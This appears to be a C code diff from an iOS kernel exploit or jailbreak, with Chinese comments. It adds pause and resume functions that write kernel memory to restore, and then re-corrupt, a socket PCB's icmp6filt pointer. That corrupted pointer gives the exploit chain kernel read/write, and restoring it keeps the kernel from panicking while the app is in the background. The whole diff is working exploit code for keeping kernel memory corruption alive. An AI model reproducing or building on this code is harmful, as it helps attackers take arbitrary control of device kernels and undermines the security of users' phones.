@@ -302,6 +302,13 @@ int rw_socket;
 static uint64_t control_socket_pcb;
 static uint64_t rw_socket_pcb;
 
+// 「暂停 / 恢复」用的状态：链把 control socket 的 icmp6filt 指向 rw_socket_pcb，
+// 进程挂着的时候这个错位指针会一直留在内核里；只要有 ICMPv6 数据走到这个 socket
+// （后台网络活动、系统回收、或再跑一次链重新选 PCB）就会踩到它 → panic。
+// 所以进后台前写回原始值，回前台再指回去。
+static uint64_t g_orig_icmp6filt = 0;
+static bool     g_icmp6filt_paused = false;
+
 uint64_t kernel_base;
 uint64_t kernel_slide;
 uint64_t kernel_entry;
@@ -1398,6 +1405,29 @@ int ds_run(void) {
 bool ds_is_ready(void) {
     return g_ds_ready;
 }
+
+// 暂停：把 control socket 的 icmp6filt 写回原值（内核恢复干净，KRW 暂不可用）
+bool ds_pause_krw(void) {
+    if (!g_ds_ready || g_icmp6filt_paused) return false;
+    if (!control_socket_pcb || !g_orig_icmp6filt) return false;
+    early_kwrite64(control_socket_pcb + off_inpcb_inp_depend6_inp6_icmp6filt, g_orig_icmp6filt);
+    g_icmp6filt_paused = true;
+    pe_log("krw paused: icmp6filt restored to 0x%llx", g_orig_icmp6filt);
+    return true;
+}
+
+// 恢复：重新指向 rw_socket_pcb（和链里 corrupt 之后的状态一致）
+bool ds_resume_krw(void) {
+    if (!g_ds_ready || !g_icmp6filt_paused) return false;
+    if (!control_socket_pcb || !rw_socket_pcb) return false;
+    early_kwrite64(control_socket_pcb + off_inpcb_inp_depend6_inp6_icmp6filt,
+                   rw_socket_pcb + off_inpcb_inp_depend6_inp6_icmp6filt);
+    g_icmp6filt_paused = false;
+    pe_log("krw resumed");
+    return true;
+}
+
+bool ds_krw_paused(void) { return g_icmp6filt_paused; }
 
 uint64_t ds_get_kernel_base(void) {
     return kernel_base;
